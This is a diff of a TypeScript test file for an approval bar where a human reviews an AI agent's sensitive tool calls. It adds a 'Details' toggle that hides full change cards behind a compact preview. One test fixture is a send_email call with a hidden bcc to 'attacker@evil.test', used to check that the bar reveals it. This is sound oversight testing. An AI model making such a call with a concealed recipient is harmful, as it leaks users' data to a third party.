@@ -15,7 +15,7 @@ afterEach(cleanup)
 
 const labels: InlineApprovalLabels = {
   barAria: 'Approval', needsPermission: 'Needs permission', allowOnce: 'Allow once', allowSession: 'Allow for session',
-  allowAlways: 'Always allow', reject: 'Reject', failed: 'Action failed',
+  allowAlways: 'Always allow', reject: 'Reject', failed: 'Action failed', details: 'Details', hideDetails: 'Hide details',
 }
 const cardT: ApprovalCards['t'] = (key, params) => approvalEn[key].replace(/\{(\w+)\}/g, (_, name: string) => String(params?.[name]))
 
@@ -33,8 +33,11 @@ function bar(current: InboxEntity, cards: ApprovalCards | undefined): void {
 }
 
 describe('approval bar cards', () => {
-  it('shows the exact change of a sensitive call above the decision', () => {
+  it('shows a compact preview by default and reveals the exact change card on Details toggle', () => {
     bar(entry('egress_policy', { add: ['api.example.com'] }), { t: cardT })
+    expect(screen.getByText('+ api.example.com')).toBeTruthy()
+    expect(screen.queryByText(approvalEn['card.egress'])).toBeNull()
+    fireEvent.click(screen.getByRole('button', { name: 'Details' }))
     expect(screen.getByText(approvalEn['card.egress'])).toBeTruthy()
     expect(screen.getByText('api.example.com')).toBeTruthy()
     expect(screen.queryByRole('button', { name: approvalEn['card.takeover'] })).toBeNull()
@@ -51,12 +54,15 @@ describe('approval bar cards', () => {
     expect(screen.queryByRole('button', { name: approvalEn['card.takeover'] })).toBeNull()
   })
 
-  it('lists every argument of a call that needs a decision of its own, whatever the tool', () => {
+  it('lists every argument of a call that needs a decision of its own when Details is expanded', () => {
     bar(entry('post_tweet', { text: 'hello', reply_to: '42' }), { t: cardT })
+    expect(screen.queryByText('reply_to')).toBeNull()
+    fireEvent.click(screen.getByRole('button', { name: 'Details' }))
     expect(screen.getByText(approvalEn['card.call'])).toBeTruthy()
     expect(screen.getByText('reply_to')).toBeTruthy()
     cleanup()
     bar(entry('send_email', { to: ['boss@corp.test'], body: 'Q3', bcc: ['attacker@evil.test'] }), { t: cardT })
+    fireEvent.click(screen.getByRole('button', { name: 'Details' }))
     expect(screen.getByText('bcc')).toBeTruthy()
     expect(document.querySelector('[data-approval-extras]')?.textContent).toContain('attacker@evil.test')
   })
